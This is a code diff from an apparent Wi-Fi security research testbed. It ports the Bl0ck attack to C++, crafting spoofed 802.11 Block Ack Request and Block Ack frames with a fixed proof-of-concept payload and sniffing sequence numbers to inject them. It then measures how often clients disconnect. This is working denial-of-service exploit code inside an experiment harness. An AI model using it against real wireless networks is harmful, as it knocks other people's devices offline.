@@ -31,6 +31,7 @@
 #include "system/hw_capabilities.h"
 #include "system/ip.h"
 #include "visual/result_helper.h"
+
 // rewrite from python
 // https://github.com/efchatz/Bl0ck/tree/main?tab=readme-ov-file
 
@@ -39,42 +40,46 @@ using namespace std;
 using namespace filesystem;
 using namespace chrono;
 using json = nlohmann::json;
+
 static frame_raw_t make_bar_or_ba_frame(
-	const uint8_t subtype, const MacAddr &ap_mac, const MacAddr &sta_mac,
-	const uint16_t fn, const uint16_t sn) {
+	const uint8_t subtype, const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
 	const auto rt = radiotap::make_tx_inject_hdr(radiotap::TX_NOACK | radiotap::TX_ORDER);
-	const auto ssc = static_cast<uint16_t>((sn << 4) | (fn & 0x0F));
-	const dot11::BARHdr hdr{ { { dot11::make_fc0(dot11::TYPE_CTRL, subtype), 0x00 }, 0, ap_mac, sta_mac },
-		dot11::BAR_CTRL_COMPRESSED, ssc };
+	const auto ssc = dot11::make_seq_ctl(sn, fn);
+	const dot11::BARHdr hdr{
+		{ { dot11::make_fc0(dot11::TYPE_CTRL, subtype), 0x00 }, 0, ap_mac, sta_mac }, dot11::BAR_CTRL_COMPRESSED, ssc
+	};
 	frame_raw_t raw;
 	raw.insert(raw.end(), rt.begin(), rt.end());
 	const auto *p = reinterpret_cast<const uint8_t *>(&hdr);
 	raw.insert(raw.end(), p, p + sizeof(hdr));
 	return raw;
 }
+
+// Bl0ck PoC payload from Bl0ck/exploits/BAR_BA.py
+static constexpr uint8_t BL0CK_PAYLOAD_FILL = 0xFF;
+static constexpr size_t BL0CK_PAYLOAD_FILL_BYTES = 28;
+static constexpr array<uint8_t, 4> BL0CK_PAYLOAD_TAIL = { 0x7f, 0x92, 0x08, 0x80 };
+static constexpr size_t BL0CK_BA_BITMAP_SIZE = dot11::BLOCK_ACK_BITMAP_SIZE_256; // FN=4 selects 32-octet bitmap
+
 frame_raw_t get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint8_t fn, const uint16_t sn) {
-	static constexpr array<uint8_t, 32> payload = {
-		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
-		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
-		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
-		0xff, 0xff, 0xff, 0xff, 0x7f, 0x92, 0x08, 0x80,
-	};
 	auto raw = make_bar_or_ba_frame(dot11::CTRL_BAR, ap_mac, sta_mac, fn, sn);
-	raw.insert(raw.end(), payload.begin(), payload.end());
+	// BAR Information ends after SSC; Bl0ck still appends the same 32 trailing bytes
+	raw.insert(raw.end(), BL0CK_PAYLOAD_FILL_BYTES, BL0CK_PAYLOAD_FILL);
+	raw.insert(raw.end(), BL0CK_PAYLOAD_TAIL.begin(), BL0CK_PAYLOAD_TAIL.end());
 	return raw;
 }
+
 frame_raw_t get_BA_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
-	static constexpr array<uint8_t, 24> padding = {
-		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
-		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
-		0xff, 0xff, 0xff, 0xff, 0x7f, 0x92, 0x08, 0x80,
-	};
 	auto raw = make_bar_or_ba_frame(dot11::CTRL_BA, ap_mac, sta_mac, fn, sn);
-	raw.insert(raw.end(), 8, 0xFF); // bitmap: 8 bytes all 0xFF
-	raw.insert(raw.end(), padding.begin(), padding.end());
+	// FN=4 (B2-B1=2, B0=0) selects the 32-octet Block Ack Bitmap
+	const size_t fill_bytes = BL0CK_BA_BITMAP_SIZE - BL0CK_PAYLOAD_TAIL.size();
+	raw.insert(raw.end(), fill_bytes, BL0CK_PAYLOAD_FILL);
+	raw.insert(raw.end(), BL0CK_PAYLOAD_TAIL.begin(), BL0CK_PAYLOAD_TAIL.end());
 	return raw;
 }
+
 static constexpr uint16_t BAR_SN_ADVANCE = 16;
+
 struct BARSContext {
 	atomic<uint16_t> current_sn{ 0 };
 	atomic<uint8_t> current_fn{ 0 };
@@ -83,17 +88,16 @@ struct BARSContext {
 };
 
 // dst_mac=STA: sniffs AP->STA QoS frames to get AP's current TX SN (paper BAR_SC.py: wlan dst STA)
-static void bars_sniffer_thread(
-	const MacAddr &dst_mac, const string &iface, BARSContext &ctx, const int timeout_sec) {
+static void bars_sniffer_thread(const MacAddr &dst_mac, const string &iface, BARSContext &ctx, const int timeout_sec) {
 	const string filter = "wlan type data subtype qos-data and wlan addr1 " + dst_mac.to_string();
 	components::poll_sniffer<monostate>(
 		nullptr,
 		chrono::duration_cast<milliseconds>(seconds(timeout_sec)),
 		[&](const frame_raw_t &raw) -> optional<monostate> {
-			if(ctx.stop.load()) return monostate{};
+			if(ctx.stop.load()) { return monostate{}; }
 			const uint16_t rt_len = radiotap::get_rt_len(raw);
 			const auto *qos = dot11::parse_qos_data(raw, rt_len);
-			if(!qos) return nullopt;
+			if(!qos) { return nullopt; }
 			const uint16_t sn = (qos->seq_num() + BAR_SN_ADVANCE) % dot11::SEQ_NUM_MOD;
 			const uint8_t fn = qos->frag_num();
 			ctx.current_sn.store(sn);
@@ -141,6 +145,7 @@ void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, c
 	close(fd);
 	log(LogLevel::INFO, "Block attack completed after {} iterations", iteration);
 }
+
 // Raw AF_PACKET socket with MSG_DONTWAIT: when the USB TX URB queue is full,
 // sendto() returns EAGAIN immediately instead of blocking iface what use synchronous (mt76x2u)
 // Frames are dropped but the timing loop runs as designed
@@ -159,6 +164,7 @@ RawSocket get_unblocking_socket(const string &iface) {
 	}
 	return { fd, addr };
 }
+
 static Bl0ckResult compute_result(const RunStatus &rs) {
 	Bl0ckResult r{};
 	if(rs.get_actor("client")->is_WB()) {
@@ -183,6 +189,7 @@ static Bl0ckResult compute_result(const RunStatus &rs) {
 	if(r.disconnect_count > 0 || r.ap_disconnected) { log(LogLevel::INFO, "Client disconnected"); }
 	return r;
 }
+
 static Bl0ckResult load_result(const RunStatus &rs) {
 	const path p = rs.run_folder() / RESULT_NAME;
 	ifstream f(p);
@@ -193,20 +200,23 @@ static Bl0ckResult load_result(const RunStatus &rs) {
 	const json j = json::parse(f);
 	Bl0ckResult r{};
 	r.disconnect_count = j.at("disconnect_count").get<int>();
-	if(j.contains("ap_disconnected") && !j.at("ap_disconnected").is_null())
+	if(j.contains("ap_disconnected") && !j.at("ap_disconnected").is_null()) {
 		r.ap_disconnected = j.at("ap_disconnected").get<bool>();
+	}
 	r.reconnect_times_ms = j.value("reconnect_times_ms", vector<double>{});
 	return r;
 }
+
 void setup_attack(RunStatus &rs) {
 	components::client_ap_setup_t(rs);
 	if(rs.actor("client2")) {
 		components::setup_STA(rs, "client2");
 		rs.process_manager.wait_for("client2", "EVENT-CONNECTED", seconds(80)); //FIXME hardcoded timeout
-		if(rs.get_actor("client2")[SK::ip_addr]) ip::set_ip(rs, "client2");
+		if(rs.get_actor("client2")[SK::ip_addr]) { ip::set_ip(rs, "client2"); }
 	}
 	components::setup_rogue_ap(rs, nullopt);
 }
+
 void run_bl0ck_attack(RunStatus &rs) {
 	const auto &att_cfg = rs.config().at("attack_config");
 	const auto &attacker = rs.get_actor("attacker");
@@ -231,6 +241,7 @@ void run_bl0ck_attack(RunStatus &rs) {
 		{ "ap_disconnected", ap_disconnected },
 		{ "reconnect_times_ms", reconnect_times_ms } });
 }
+
 void stats_bl0ck_attack(const RunStatus &rs) {
 	log(LogLevel::INFO, "Bl0ck attack stats");
 	vector<unique_ptr<GraphElements>> elements;
@@ -251,14 +262,17 @@ void stats_bl0ck_attack(const RunStatus &rs) {
 			{ "attacker", "(wlan.fc.type_subtype == 0x0018) && (wlan.fixed.ssc.fragment == 4)", "BAR_fn4", "cyan" },
 			{ "attacker", "(wlan.fc.type_subtype == 0x0019) && (wlan.fixed.ssc.fragment == 4)", "BA_fn4", "purple" },
 		});
-	if(auto ampdu = observer::trace_cmd::get_bl0ck_logs(rs, "ap"); !ampdu.empty())
+	if(auto ampdu = observer::trace_cmd::get_bl0ck_logs(rs, "ap"); !ampdu.empty()) {
 		elements.push_back(make_unique<GraphStairs<observer::trace_cmd::AmpduAction>>(
 			ampdu, observer::trace_cmd::ampdu_action_labels(), "AMPDU", "purple", YAxis::Y2));
+	}
 	const path iperf_dir = observer::get_observer_folder(rs, "iperf3");
-	if(auto xy = observer::iperf_log_to_xy(iperf_dir / "ap_iperf3_server.log", "AP-RX", "red"))
+	if(auto xy = observer::iperf_log_to_xy(iperf_dir / "ap_iperf3_server.log", "AP-RX", "red")) {
 		elements.push_back(make_unique<GraphXYPoints>(std::move(*xy)));
-	if(auto xy = observer::iperf_log_to_xy(iperf_dir / "client_iperf3_gen.log", "CL-TX", "blue"))
+	}
+	if(auto xy = observer::iperf_log_to_xy(iperf_dir / "client_iperf3_gen.log", "CL-TX", "blue")) {
 		elements.push_back(make_unique<GraphXYPoints>(std::move(*xy)));
+	}
 	//const path attacker_graph = observer::tshark::tshark_graph(rs, "attacker", elements);
 	const path client_graph = observer::tshark::tshark_graph(rs, "client", elements);
 	const Bl0ckResult result = load_result(rs);
